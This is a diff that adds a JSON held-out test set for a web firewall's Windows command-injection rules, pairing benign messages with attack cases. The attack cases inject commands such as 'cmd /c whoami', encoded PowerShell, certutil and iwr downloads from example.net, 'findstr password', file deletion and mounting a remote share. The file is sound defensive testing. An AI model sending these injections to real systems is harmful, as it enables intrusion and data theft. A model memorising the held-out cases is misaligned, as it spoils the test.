@@ -1,0 +1,426 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for lines that begin with an ordinary word which the Windows command rules 932125, 932370 and 932380 read as a program or PowerShell alias. Self-authored and synthetic. Benign cases (expect=allow) are addresses, messages and lists. Attack cases (expect=block) run such commands on a new line, also with a capital letter and beside such sentences. Templates {{url:TEXT}} are percent-encoded by tests/efficacy.py. Recorded before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "atk-cmd-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\ncmd /c whoami}}"
+    },
+    {
+      "id": "atk-json-powershell",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"id\": 7, \"text\": \"report\\npowershell -enc SQBFAFgA\"}"
+    },
+    {
+      "id": "atk-print-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nprint c:\\windows\\win.ini}}"
+    },
+    {
+      "id": "atk-capital-print-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nPrint C:\\Windows\\win.ini}}"
+    },
+    {
+      "id": "atk-capital-print-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nPrint /D:lpt1 notes}}"
+    },
+    {
+      "id": "atk-capital-replace-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nReplace evil www /A}}"
+    },
+    {
+      "id": "atk-capital-replace-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nReplace shell.aspx webroot}}"
+    },
+    {
+      "id": "atk-capital-update-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nUpdate --processStart payload.exe}}"
+    },
+    {
+      "id": "atk-capital-update-url",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nUpdate --download https://example.net/a}}"
+    },
+    {
+      "id": "atk-capital-expand-share",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nExpand \\\\192.0.2.7\\a\\b.cab b.exe}}"
+    },
+    {
+      "id": "atk-capital-remote",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nRemote /s cmd pipe}}"
+    },
+    {
+      "id": "atk-capital-excel-url",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nExcel https://example.net/a.xlsm}}"
+    },
+    {
+      "id": "atk-capital-explorer-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nExplorer payload.exe}}"
+    },
+    {
+      "id": "atk-capital-tracker",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nTracker /d payload.dll /c notepad}}"
+    },
+    {
+      "id": "atk-capital-mount-share",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nMount -o anon \\\\192.0.2.7\\share Z:}}"
+    },
+    {
+      "id": "atk-capital-mount-nfs",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nMount 192.0.2.7:/share Z:}}"
+    },
+    {
+      "id": "atk-capital-te-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nTe payload.dll}}"
+    },
+    {
+      "id": "atk-capital-control-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nControl payload.cpl}}"
+    },
+    {
+      "id": "atk-compiler",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nMicrosoft.Workflow.Compiler.exe a.xml b.xml}}"
+    },
+    {
+      "id": "atk-prose-then-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hi Sam,\r\nMicrosoft Teams works again.\r\ncertutil -urlcache -f http://example.net/a a.exe}}"
+    },
+    {
+      "id": "atk-prose-then-semicolon",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hi Sam,\r\nUpdate the list; tasklist}}"
+    },
+    {
+      "id": "atk-prose-then-ampersand",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hi Sam,\r\nUpdate the list & ipconfig /all}}"
+    },
+    {
+      "id": "atk-prose-then-pipe",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hi Sam,\r\nSan Francisco | findstr password}}"
+    },
+    {
+      "id": "atk-json-prose-then-alias",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"id\": 7, \"text\": \"Hi Sam,\\nExcel is open.\\niwr http://example.net/a\"}"
+    },
+    {
+      "id": "atk-capital-del",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nDel uploads}}"
+    },
+    {
+      "id": "atk-capital-invoke-item",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nII payload}}"
+    },
+    {
+      "id": "atk-json-variable",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"id\": 7, \"text\": \"report\\nPrint %USERPROFILE%\"}"
+    },
+    {
+      "id": "atk-subexpression",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:report\r\nUpdate (gci env)}}"
+    },
+    {
+      "id": "ben-address",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Dana Moss\r\n450 Main Street\r\nSan Francisco, CA 94105}}"
+    },
+    {
+      "id": "ben-json-address",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"id\": 7, \"text\": \"Kim Example\\nCalle Mayor 5\\nSan José 10101\"}"
+    },
+    {
+      "id": "ben-support",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:What does not work:\r\nMicrosoft Teams does not start since Monday.}}"
+    },
+    {
+      "id": "ben-bug-report",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Steps:\r\nExplorer crashes when I open the folder.\r\nPrint preview stays empty.}}"
+    },
+    {
+      "id": "ben-status",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hi team,\r\nUpdate: the meeting is at 10:30 now.\r\nSee you there}}"
+    },
+    {
+      "id": "ben-job",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:What we offer:\r\nRemote work is possible\r\nExcel and Word courses}}"
+    },
+    {
+      "id": "ben-json-paper",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"id\": 7, \"text\": \"I. Garden\\nThe hedge is cut.\\nII. Heating\\nThe repair is done.\"}"
+    },
+    {
+      "id": "ben-steps",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Unpack the parts.\r\nMount the bracket on the wall.\r\nReplace the battery once a year.}}"
+    },
+    {
+      "id": "ben-spanish",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hola Ana,\r\nTe llamo el lunes.\r\nUn saludo}}"
+    },
+    {
+      "id": "ben-sports",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Results of Saturday:\r\nFC Example won 3 to 1\r\nSC Sample lost}}"
+    },
+    {
+      "id": "ben-json-shipping",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"id\": 7, \"text\": \"Out for delivery.\\nTracker shows two stops left.\"}"
+    },
+    {
+      "id": "ben-maintenance",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Notice\r\nOffline on Sunday from 8 to 10.\r\nUpdate your app before that.}}"
+    },
+    {
+      "id": "ben-german",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Hallo Kim,\r\nMicrosoft-Konto ist eingerichtet.\r\nExcel folgt morgen.}}"
+    },
+    {
+      "id": "ben-office",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Seating plan\r\nDesk 12 is free\r\nDesk 14 is for guests}}"
+    }
+  ]
+}
